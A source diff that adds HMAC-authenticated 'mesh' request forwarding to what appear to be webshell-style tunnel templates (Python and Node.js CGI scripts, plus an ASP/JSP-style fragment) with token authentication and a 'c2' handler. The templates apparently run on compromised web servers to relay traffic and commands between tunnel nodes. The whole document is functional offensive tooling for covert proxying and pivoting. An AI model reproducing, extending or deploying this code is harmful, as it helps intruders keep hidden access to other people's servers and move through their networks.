@@ -1243,8 +1243,8 @@ void DswProcess() {
 </script><% DswProcess(); %>"###;
 
 const PYTHON_TUNNEL_TEMPLATE: &str = r###"#!/usr/bin/env python3
-import sys, os, json, time, socket, select, struct, hashlib, hmac, tempfile, ipaddress, fcntl, base64, subprocess
-from urllib.parse import parse_qs
+import sys, os, json, time, socket, select, struct, hashlib, hmac, tempfile, ipaddress, fcntl, base64, subprocess, ssl
+from urllib.parse import parse_qs, urlparse
 
 HASH = "__TOKEN_HASH__"
 MAX_FRAME = 16384
@@ -1422,11 +1422,16 @@ def do_c2_clear():
     else:
         send_json(result)
 
+MESH_NODE_ACTIVE = None
+
 def headers(ctype, status=None):
     hdr = ""
     if status:
         hdr += "Status: " + status + "\r\n"
-    hdr += "Content-Type: " + ctype + "\r\nCache-Control: no-store\r\nX-Accel-Buffering: no\r\n\r\n"
+    hdr += "Content-Type: " + ctype + "\r\nCache-Control: no-store\r\nX-Accel-Buffering: no\r\n"
+    if MESH_NODE_ACTIVE:
+        hdr += "X-DSW-Mesh-Node: " + MESH_NODE_ACTIVE + "\r\n"
+    hdr += "\r\n"
     sys.stdout.buffer.write(hdr.encode("utf-8"))
     sys.stdout.buffer.flush()
 
@@ -1458,6 +1463,202 @@ def read_body():
     if length <= 0:
         return b""
     return sys.stdin.buffer.read(length)
+
+def mesh_config():
+    node = (os.environ.get("DSW_MESH_NODE") or "").strip()
+    cfg_path = (os.environ.get("DSW_MESH_CONFIG") or "").strip()
+    if not node or not cfg_path or not os.path.isfile(cfg_path):
+        return None
+    try:
+        with open(cfg_path, "r", encoding="utf-8") as f:
+            cfg = json.load(f)
+    except Exception:
+        return None
+    if not isinstance(cfg, dict):
+        return None
+    secret = cfg.get("secret")
+    if not isinstance(secret, str) or not secret:
+        return None
+    peers = cfg.get("peers")
+    return {"node": node, "secret": secret, "peers": peers if isinstance(peers, dict) else {}}
+
+def mesh_fail(node, status, body):
+    try:
+        hdr = "Status: %d\r\nContent-Type: text/plain\r\nCache-Control: no-store\r\nX-Accel-Buffering: no\r\nX-DSW-Mesh-Node: %s\r\n\r\n" % (status, node)
+        sys.stdout.buffer.write(hdr.encode("utf-8"))
+        sys.stdout.buffer.write(body.encode("utf-8"))
+        sys.stdout.buffer.flush()
+    except OSError:
+        pass
+
+def mesh_forward(cfg, peer_url, owner, req_uri, method):
+    parsed = urlparse(peer_url)
+    if parsed.scheme not in ("http", "https") or not parsed.hostname:
+        mesh_fail(cfg["node"], 502, "MESH_PEER_UNAVAILABLE")
+        return
+    scheme = parsed.scheme
+    host = parsed.hostname
+    try:
+        port = parsed.port or (443 if scheme == "https" else 80)
+    except ValueError:
+        port = 443 if scheme == "https" else 80
+    path = parsed.path or "/"
+    qs = os.environ.get("QUERY_STRING", "")
+    target = path + ("?" + qs if qs else "")
+    body = read_body() if method == "POST" else b""
+    ts = str(int(time.time()))
+    msg = (method + "\n" + target + "\n" + ts + "\n" + cfg["node"]).encode("utf-8")
+    sig = hmac.new(cfg["secret"].encode("utf-8"), msg, hashlib.sha256).hexdigest()
+    host_header = ("[" + host + "]") if ":" in host else host
+    if not ((scheme == "http" and port == 80) or (scheme == "https" and port == 443)):
+        host_header += ":" + str(port)
+    lines = [
+        method + " " + target + " HTTP/1.0",
+        "Host: " + host_header,
+        "Connection: close",
+        "X-DSW-Mesh-Node: " + owner,
+        "X-DSW-Mesh-From: " + cfg["node"],
+        "X-DSW-Mesh-Ts: " + ts,
+        "X-DSW-Mesh-Sig: " + sig,
+    ]
+    token = os.environ.get("HTTP_X_DSW_TUNNEL_TOKEN", "")
+    if token:
+        lines.append("X-DSW-Tunnel-Token: " + token)
+    ctype = os.environ.get("CONTENT_TYPE", "")
+    if ctype:
+        lines.append("Content-Type: " + ctype.replace("\r", "").replace("\n", ""))
+    lines.append("Content-Length: " + str(len(body)))
+    request = ("\r\n".join(lines) + "\r\n\r\n").encode("utf-8") + body
+    sock = None
+    try:
+        sock = socket.create_connection((host, port), timeout=10.0)
+        sock.settimeout(30.0)
+        if scheme == "https":
+            sock = ssl.create_default_context().wrap_socket(sock, server_hostname=host)
+        sock.sendall(request)
+        buf = b""
+        while b"\r\n\r\n" not in buf:
+            chunk = sock.recv(4096)
+            if not chunk:
+                break
+            buf += chunk
+            if len(buf) > 65536:
+                break
+        if b"\r\n\r\n" not in buf:
+            mesh_fail(cfg["node"], 502, "MESH_PEER_UNAVAILABLE")
+            return
+        head, rest = buf.split(b"\r\n\r\n", 1)
+        hlines = head.split(b"\r\n")
+        status = 200
+        if hlines and hlines[0].startswith(b"HTTP/"):
+            parts = hlines[0].split()
+            if len(parts) >= 2 and parts[1].isdigit():
+                status = int(parts[1])
+        out_headers = []
+        chunked = False
+        got_owner = False
+        for line in hlines[1:]:
+            if b":" not in line:
+                continue
+            name, value = line.split(b":", 1)
+            name_s = name.decode("latin-1").strip()
+            val_s = value.decode("latin-1").strip()
+            lower = name_s.lower()
+            if lower == "transfer-encoding" and "chunked" in val_s.lower():
+                chunked = True
+            if lower in ("connection", "transfer-encoding", "content-length", "keep-alive", "server", "date", "x-powered-by"):
+                continue
+            if lower == "x-dsw-mesh-node":
+                got_owner = True
+            out_headers.append((name_s, val_s))
+        if not got_owner:
+            out_headers.append(("X-DSW-Mesh-Node", owner))
+        out = sys.stdout.buffer
+        hdr = ""
+        if status != 200:
+            hdr += "Status: " + str(status) + "\r\n"
+        for name, val in out_headers:
+            hdr += name + ": " + val + "\r\n"
+        hdr += "Cache-Control: no-store\r\nX-Accel-Buffering: no\r\n\r\n"
+        out.write(hdr.encode("latin-1", "replace"))
+        out.flush()
+        if chunked:
+            data = rest
+            done = False
+            while not done:
+                while b"\r\n" not in data:
+                    chunk = sock.recv(4096)
+                    if not chunk:
+                        done = True
+                        break
+                    data += chunk
+                if done:
+                    break
+                line, data = data.split(b"\r\n", 1)
+                try:
+                    size = int(line.split(b";")[0].strip(), 16)
+                except ValueError:
+                    break
+                if size <= 0:
+                    break
+                while len(data) < size + 2:
+                    chunk = sock.recv(4096)
+                    if not chunk:
+                        done = True
+                        break
+                    data += chunk
+                if done:
+                    break
+                piece = data[:size]
+                data = data[size + 2:]
+                out.write(piece)
+                out.flush()
+        else:
+            if rest:
+                out.write(rest)
+                out.flush()
+            while True:
+                chunk = sock.recv(8192)
+                if not chunk:
+                    break
+                out.write(chunk)
+                out.flush()
+    except (OSError, ValueError):
+        mesh_fail(cfg["node"], 502, "MESH_PEER_UNAVAILABLE")
+    finally:
+        if sock is not None:
+            try:
+                sock.close()
+            except OSError:
+                pass
+
+def mesh_dispatch(method):
+    global MESH_NODE_ACTIVE
+    cfg = mesh_config()
+    if cfg is None:
+        return False
+    qs = os.environ.get("QUERY_STRING", "")
+    req_path = os.environ.get("PATH_INFO") or os.environ.get("SCRIPT_NAME") or ""
+    req_uri = req_path + ("?" + qs if qs else "")
+    from_node = (os.environ.get("HTTP_X_DSW_MESH_FROM") or "").strip()
+    if from_node:
+        ts = (os.environ.get("HTTP_X_DSW_MESH_TS") or "").strip()
+        sig = (os.environ.get("HTTP_X_DSW_MESH_SIG") or "").strip()
+        msg = (method + "\n" + req_uri + "\n" + ts + "\n" + from_node).encode("utf-8")
+        expect = hmac.new(cfg["secret"].encode("utf-8"), msg, hashlib.sha256).hexdigest()
+        if not ts.isdigit() or abs(int(time.time()) - int(ts)) > 300 or not hmac.compare_digest(expect, sig):
+            mesh_fail(cfg["node"], 403, "MESH_AUTH_FAIL")
+            return True
+    owner = (os.environ.get("HTTP_X_DSW_MESH_NODE") or "").strip()
+    if owner and owner != cfg["node"]:
+        peer = cfg["peers"].get(owner)
+        if not isinstance(peer, str) or not peer.strip():
+            mesh_fail(cfg["node"], 502, "MESH_PEER_UNAVAILABLE")
+            return True
+        mesh_forward(cfg, peer.strip(), owner, req_uri, method)
+        return True
+    MESH_NODE_ACTIVE = cfg["node"]
+    return False
 
 def daemon_info():
     try:
@@ -2418,9 +2619,11 @@ def main():
         sys.stdout.buffer.write(b"AUTH_FAIL")
         sys.stdout.buffer.flush()
         return
+    method = os.environ.get("REQUEST_METHOD", "GET")
+    if mesh_dispatch(method):
+        return
     params = parse_qs(os.environ.get("QUERY_STRING", ""))
     op = params.get("op", ["ping"])[0]
-    method = os.environ.get("REQUEST_METHOD", "GET")
     if op == "ping":
         send_json({"ok": True, "runtime": "python", "version": sys.version.split()[0]})
     elif op == "start":
@@ -2522,6 +2725,7 @@ const dns = require('dns');
 const crypto = require('crypto');
 const cp = require('child_process');
 const dgram = require('dgram');
+const tls = require('tls');
 
 const HASH = "__TOKEN_HASH__";
 const MAX_FRAME = 16384;
@@ -2695,12 +2899,28 @@ function authOk(token) {
 function cgiOut() {
   let started = false;
   return {
+    meshNode: "",
     start(type, status) {
       if (started) return;
       started = true;
       let h = "";
       if (status) h += "Status: " + status + "\r\n";
-      h += "Content-Type: " + type + "\r\nCache-Control: no-store\r\nX-Accel-Buffering: no\r\n\r\n";
+      h += "Content-Type: " + type + "\r\nCache-Control: no-store\r\nX-Accel-Buffering: no\r\n";
+      if (this.meshNode) h += "X-DSW-Mesh-Node: " + this.meshNode + "\r\n";
+      h += "\r\n";
+      fs.writeSync(1, h);
+    },
+    rawStart(status, headers) {
+      if (started) return;
+      started = true;
+      let h = "";
+      const code = status ? parseInt(String(status), 10) || 200 : 200;
+      if (code !== 200) h += "Status: " + code + "\r\n";
+      for (const [name, value] of headers) {
+        if (!name || /[\r\n]/.test(name) || /[\r\n]/.test(String(value))) continue;
+        h += name + ": " + value + "\r\n";
+      }
+      h += "Cache-Control: no-store\r\nX-Accel-Buffering: no\r\n\r\n";
       fs.writeSync(1, h);
     },
     write(buf) {
@@ -2714,15 +2934,36 @@ function cgiOut() {
 function httpOut(res) {
   let started = false;
   return {
+    meshNode: "",
     start(type, status) {
       if (started) return;
       started = true;
       const code = status ? parseInt(String(status), 10) || 200 : 200;
-      res.writeHead(code, {
+      const headers = {
         "Content-Type": type,
         "Cache-Control": "no-store",
         "X-Accel-Buffering": "no",
-      });
+      };
+      if (this.meshNode) headers["X-DSW-Mesh-Node"] = this.meshNode;
+      res.writeHead(code, headers);
+      res.flushHeaders();
+    },
+    rawStart(status, headers) {
+      if (started) return;
+      started = true;
+      const code = status ? parseInt(String(status), 10) || 200 : 200;
+      const obj = {
+        "Cache-Control": "no-store",
+        "X-Accel-Buffering": "no",
+      };
+      let hasType = false;
+      for (const [name, value] of headers) {
+        if (!name || /[\r\n]/.test(name) || /[\r\n]/.test(String(value))) continue;
+        if (name.toLowerCase() === "content-type") hasType = true;
+        obj[name] = value;
+      }
+      if (!hasType) obj["Content-Type"] = "application/octet-stream";
+      res.writeHead(code, obj);
       res.flushHeaders();
     },
     write(buf) {
@@ -4008,12 +4249,175 @@ function handleWsUpgrade(req, socket, head) {
   }
   session.attach(socket, head);
 }
-async function handle(method, params, token, readBody, out, wsAvailable) {
+function meshConfig() {
+  const node = String(process.env.DSW_MESH_NODE || "").trim();
+  const cfgPath = String(process.env.DSW_MESH_CONFIG || "").trim();
+  if (!node || !cfgPath) return null;
+  let cfg = null;
+  try { cfg = JSON.parse(fs.readFileSync(cfgPath, "utf8")); } catch (e) { return null; }
+  if (!cfg || typeof cfg !== "object") return null;
+  if (typeof cfg.secret !== "string" || !cfg.secret) return null;
+  const peers = cfg.peers && typeof cfg.peers === "object" ? cfg.peers : {};
+  return { node, secret: cfg.secret, peers };
+}
+function meshFail(out, node, status, body) {
+  try {
+    out.rawStart(status, [["Content-Type", "text/plain"], ["X-DSW-Mesh-Node", node]]);
+    out.write(Buffer.from(body));
+    out.end();
+  } catch (e) {}
+}
+function meshForward(cfg, peerUrl, owner, requestUri, method, body, reqHeaders, out) {
+  return new Promise((resolve) => {
+    let parsed;
+    try { parsed = new URL(peerUrl); }
+    catch (e) { meshFail(out, cfg.node, 502, "MESH_PEER_UNAVAILABLE"); resolve(); return; }
+    if (parsed.protocol !== "http:" && parsed.protocol !== "https:") {
+      meshFail(out, cfg.node, 502, "MESH_PEER_UNAVAILABLE");
+      resolve();
+      return;
+    }
+    const secure = parsed.protocol === "https:";
+    const host = parsed.hostname;
+    let port = parsed.port ? parseInt(parsed.port, 10) : (secure ? 443 : 80);
+    if (!Number.isInteger(port) || port <= 0) port = secure ? 443 : 80;
+    const path = parsed.pathname || "/";
+    let target = path;
+    if (requestUri && requestUri.indexOf("?") >= 0) target += requestUri.slice(requestUri.indexOf("?"));
+    const ts = String(Math.floor(Date.now() / 1000));
+    const sig = crypto.createHmac("sha256", cfg.secret)
+      .update(method + "\n" + target + "\n" + ts + "\n" + cfg.node, "utf8")
+      .digest("hex");
+    const hostHeader = (host.indexOf(":") >= 0 && !host.startsWith("[") ? "[" + host + "]" : host)
+      + (((secure && port === 443) || (!secure && port === 80)) ? "" : ":" + port);
+    const lines = [
+      method + " " + target + " HTTP/1.0",
+      "Host: " + hostHeader,
+      "Connection: close",
+      "X-DSW-Mesh-Node: " + owner,
+      "X-DSW-Mesh-From: " + cfg.node,
+      "X-DSW-Mesh-Ts: " + ts,
+      "X-DSW-Mesh-Sig: " + sig,
+    ];
+    const token = reqHeaders["x-dsw-tunnel-token"] || "";
+    if (token) lines.push("X-DSW-Tunnel-Token: " + token);
+    const ctype = reqHeaders["content-type"] || "";
+    if (ctype) lines.push("Content-Type: " + String(ctype).replace(/[\r\n]/g, ""));
+    lines.push("Content-Length: " + body.length);
+    const request = Buffer.concat([
+      Buffer.from(lines.join("\r\n") + "\r\n\r\n", "utf8"),
+      body,
+    ]);
+    let settled = false;
+    let sock = null;
+    let buf = Buffer.alloc(0);
+    let headersDone = false;
+    const finish = () => {
+      if (settled) return;
+      settled = true;
+      try { out.end(); } catch (e) {}
+      try { if (sock) sock.destroy(); } catch (e) {}
+      resolve();
+    };
+    const fail = () => {
+      if (settled) return;
+      if (!headersDone) {
+        settled = true;
+        meshFail(out, cfg.node, 502, "MESH_PEER_UNAVAILABLE");
+        try { if (sock) sock.destroy(); } catch (e) {}
+        resolve();
+      } else {
+        finish();
+      }
+    };
+    const onConnect = () => {
+      try { sock.write(request); } catch (e) { fail(); }
+    };
+    try {
+      if (secure) {
+        sock = tls.connect({ host, port, servername: host }, onConnect);
+      } else {
+        sock = net.createConnection({ host, port }, onConnect);
+      }
+    } catch (e) { fail(); return; }
+    sock.setTimeout(30000, () => fail());
+    sock.on("data", (chunk) => {
+      if (settled) return;
+      if (!headersDone) {
+        buf = Buffer.concat([buf, chunk]);
+        const idx = buf.indexOf("\r\n\r\n");
+        if (idx < 0) {
+          if (buf.length > 65536) fail();
+          return;
+        }
+        const headText = buf.subarray(0, idx).toString("latin1");
+        const rest = buf.subarray(idx + 4);
+        const linesH = headText.split("\r\n");
+        let status = 200;
+        const m = /^HTTP\/\S+\s+(\d{3})/.exec(linesH[0] || "");
+        if (m) status = parseInt(m[1], 10);
+        const outHeaders = [];
+        let gotOwner = false;
+        for (let i = 1; i < linesH.length; i++) {
+          const line = linesH[i];
+          const p = line.indexOf(":");
+          if (p < 0) continue;
+          const name = line.slice(0, p).trim();
+          const value = line.slice(p + 1).trim();
+          const lower = name.toLowerCase();
+          if (["connection", "transfer-encoding", "content-length", "keep-alive", "server", "date", "x-powered-by"].includes(lower)) continue;
+          if (lower === "x-dsw-mesh-node") gotOwner = true;
+          outHeaders.push([name, value]);
+        }
+        if (!gotOwner) outHeaders.push(["X-DSW-Mesh-Node", owner]);
+        headersDone = true;
+        try {
+          out.rawStart(status, outHeaders);
+          if (rest.length > 0) out.write(rest);
+        } catch (e) { finish(); }
+        return;
+      }
+      try { out.write(chunk); } catch (e) { finish(); }
+    });
+    sock.on("error", () => fail());
+    sock.on("timeout", () => fail());
+    sock.on("close", () => finish());
+  });
+}
+async function handle(method, params, token, readBody, out, wsAvailable, requestUri, reqHeaders) {
   if (!authOk(token)) {
     out.start("text/plain", "403 Forbidden");
     out.write(Buffer.from("AUTH_FAIL"));
     out.end();
     return;
+  }
+  const mesh = meshConfig();
+  if (mesh) {
+    const inHeaders = reqHeaders || {};
+    const fromNode = String(inHeaders["x-dsw-mesh-from"] || "").trim();
+    if (fromNode) {
+      const ts = String(inHeaders["x-dsw-mesh-ts"] || "").trim();
+      const sig = String(inHeaders["x-dsw-mesh-sig"] || "").trim();
+      const msg = method.toUpperCase() + "\n" + (requestUri || "") + "\n" + ts + "\n" + fromNode;
+      const expect = crypto.createHmac("sha256", mesh.secret).update(msg, "utf8").digest("hex");
+      const fresh = /^\d+$/.test(ts) && Math.abs(Math.floor(Date.now() / 1000) - parseInt(ts, 10)) <= 300;
+      if (!fresh || !tokenEquals(expect, sig)) {
+        meshFail(out, mesh.node, 403, "MESH_AUTH_FAIL");
+        return;
+      }
+    }
+    const owner = String(inHeaders["x-dsw-mesh-node"] || "").trim();
+    if (owner && owner !== mesh.node) {
+      const peer = mesh.peers[owner];
+      if (typeof peer !== "string" || !peer.trim()) {
+        meshFail(out, mesh.node, 502, "MESH_PEER_UNAVAILABLE");
+        return;
+      }
+      const body = method.toUpperCase() === "POST" ? await readBody() : Buffer.alloc(0);
+      await meshForward(mesh, peer.trim(), owner, requestUri || "", method.toUpperCase(), body, inHeaders, out);
+      return;
+    }
+    out.meshNode = mesh.node;
   }
   const op = params.get("op") || "ping";
   if (op === "ping") {
@@ -4154,9 +4558,19 @@ function readCgiBody() {
 async function runCgi() {
   const out = cgiOut();
   const token = process.env.HTTP_X_DSW_TUNNEL_TOKEN || "";
-  const params = new URLSearchParams(process.env.QUERY_STRING || "");
   const method = process.env.REQUEST_METHOD || "GET";
-  try { await handle(method, params, token, readCgiBody, out, false); } catch (e) {}
+  const qs = process.env.QUERY_STRING || "";
+  const params = new URLSearchParams(qs);
+  const scriptPath = process.env.SCRIPT_NAME || process.env.PATH_INFO || "";
+  const requestUri = scriptPath + (qs ? "?" + qs : "");
+  const reqHeaders = {};
+  for (const key of Object.keys(process.env)) {
+    if (key.startsWith("HTTP_")) {
+      reqHeaders[key.slice(5).toLowerCase().replace(/_/g, "-")] = process.env[key];
+    }
+  }
+  if (process.env.CONTENT_TYPE) reqHeaders["content-type"] = process.env.CONTENT_TYPE;
+  try { await handle(method, params, token, readCgiBody, out, false, requestUri, reqHeaders); } catch (e) {}
 }
 
 function runServer() {
@@ -4177,7 +4591,7 @@ function runServer() {
       req.on("end", () => resolve(tooBig ? Buffer.alloc(MAX_PUSH + 1) : Buffer.concat(chunks)));
       req.on("error", () => resolve(Buffer.concat(chunks)));
     });
-    void handle(req.method || "GET", params, String(token), readBody, out, true)
+    void handle(req.method || "GET", params, String(token), readBody, out, true, req.url || "/", req.headers)
       .catch(() => { try { out.end(); } catch (e) {} });
   });
   server.on("upgrade", (req, socket, head) => {
